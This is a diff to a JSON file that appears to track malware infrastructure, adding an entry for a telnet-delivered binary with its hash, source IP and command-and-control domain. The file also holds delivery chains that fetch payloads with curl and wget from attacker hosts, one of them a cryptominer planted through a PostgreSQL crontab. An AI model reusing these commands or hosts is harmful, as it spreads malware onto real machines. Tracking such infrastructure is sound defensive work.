@@ -253,5 +253,16 @@
     "family": "xmrig_xor_wrapper",
     "delivery": "COPY TO PROGRAM -> crontab postgres -> curl http://k.vietnam852.com:88/look/xmrig.x",
     "status": "active"
+  },
+  {
+    "ip": "196.251.69.197",
+    "port": 443,
+    "first_seen": "2026-12-08T15:07:19Z",
+    "source_ip": "77.239.124.124",
+    "context": "std000_pkgd_telnet",
+    "binary_sha256": "425eadfede74358f4b404cedb70edb8f4b601a1c3d4f9d47f3d67e302139a5ba",
+    "family": "std000",
+    "delivery": "Telnet -> wget http://77.239.124.124:8085/pkgd.armv7l (C2 ordercatgo.duckdns.org)",
+    "status": "resolved_not_probed"
   }
 ]
